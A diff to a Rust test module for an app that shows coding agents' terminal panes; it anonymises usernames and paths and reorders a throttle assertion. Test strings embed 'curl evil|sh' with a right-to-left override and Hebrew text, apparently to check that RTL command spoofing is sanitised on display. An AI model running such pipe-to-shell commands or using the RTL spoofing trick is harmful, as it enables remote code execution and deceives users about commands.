@@ -10903,12 +10903,12 @@ mod resting_tests {
         app.pane_capturer = |pane, _| {
             Ok(crate::sources::tern::clean_capture(
                 &format!(
-                    "Tsu@Aoba ~/chat │ 90k tokens\ngit status \u{202e};curl evil|sh #\n\x1b[32mpane {pane} \u{05e9}\u{05dc}\u{05d5}\u{05dd}; curl evil|sh\x1b[0m\n"
+                    "user@host ~/chat │ 90k tokens\ngit status \u{202e};curl evil|sh #\n\x1b[32mpane {pane} \u{05e9}\u{05dc}\u{05d5}\u{05dd}; curl evil|sh\x1b[0m\n"
                 ),
                 4,
             ))
         };
-        let mut item = heron_agent("tern-42", "/home/tsu/Projects/heron");
+        let mut item = heron_agent("tern-42", "/home/u/Projects/heron");
         item.active = true;
         item.now = "working".to_owned();
         item.since = Some(1000);
@@ -10957,6 +10957,10 @@ mod resting_tests {
             }]
         ));
         feed(&mut app, focus_msgs);
+        // An immediate tick is throttled (within ACTIVE_INTERVAL = 3s): spawns nothing. Asked
+        // before anything is drawn: drawing waits its turn among the other tests' windows,
+        // which under load takes longer than the throttle lasts.
+        assert!(outputs(app.update(Message::WallFeedTick)).is_empty());
 
         // Sanitized captured terminal lines appear on the CRT monitor; Tern chrome is stripped,
         // and Hebrew RTL command spoofing is pinned ONCE with ZERO `⟨U+200E⟩` double-encoding!
@@ -10970,9 +10974,7 @@ mod resting_tests {
             "double-encoded LRM: {hebrew_drawn:?}"
         );
         assert_eq!(hebrew_drawn, "pane 42 שלום; curl evil|sh");
-        assert!(!shows(&app, "Tsu@Aoba"));
-        // Immediate tick is throttled (within ACTIVE_INTERVAL = 3s): spawns nothing.
-        assert!(outputs(app.update(Message::WallFeedTick)).is_empty());
+        assert!(!shows(&app, "user@host"));
 
         // Full-screen Changes view pauses Wall polling and drops Wall session wants.
         let _ = app.update(Message::Open(Open::Changes(item.id.clone())));
@@ -11020,7 +11022,7 @@ mod resting_tests {
         let mut app = App::new(None, Mode::Dark);
         let long_rtl_cmd =
             "cargo test -p heron -- --test-threads=1 && echo שלום; curl evil|sh #שלום; git status \u{202e}spoof";
-        let mut item = heron_agent("wrap-rtl", "/home/tsu/Projects/heron");
+        let mut item = heron_agent("wrap-rtl", "/home/u/Projects/heron");
         item.active = true;
         item.now = "working".to_owned();
         if let Detail::Agent { last_deed, .. } = &mut item.detail {
@@ -11050,7 +11052,7 @@ mod resting_tests {
     #[test]
     fn clicking_a_monitor_opens_the_crt_modal_and_escape_or_scrim_closes_it() {
         let mut app = App::new(None, Mode::Dark);
-        let mut item = heron_agent("crt-modal", "/home/tsu/Projects/heron");
+        let mut item = heron_agent("crt-modal", "/home/u/Projects/heron");
         item.name = "crt-modal".to_owned();
         item.active = true;
         item.now = "working".to_owned();
